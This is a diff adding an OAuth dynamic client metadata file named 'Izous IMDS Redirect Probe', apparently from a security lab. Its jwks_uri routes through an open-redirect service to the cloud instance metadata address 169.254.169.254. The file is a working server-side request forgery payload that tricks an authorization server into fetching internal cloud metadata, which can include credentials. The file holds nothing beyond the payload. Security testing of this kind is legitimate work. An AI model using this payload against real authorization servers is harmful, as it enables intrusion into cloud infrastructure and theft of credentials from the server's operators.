@@ -1,0 +1,19 @@
+{
+  "client_name": "Izous IMDS Redirect Probe",
+  "client_uri": "https://example.com/izous-lab",
+  "redirect_uris": [
+    "http://127.0.0.1:8765/callback"
+  ],
+  "grant_types": [
+    "authorization_code",
+    "refresh_token"
+  ],
+  "response_types": [
+    "code"
+  ],
+  "token_endpoint_auth_method": "private_key_jwt",
+  "token_endpoint_auth_signing_alg": "RS256",
+  "scope": "openid offline_access",
+  "client_id": "https://cdn.jsdelivr.net/gh/izouss/izous-cimd-lab@main/client12.json",
+  "jwks_uri": "https://httpbingo.org/redirect-to?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F"
+}
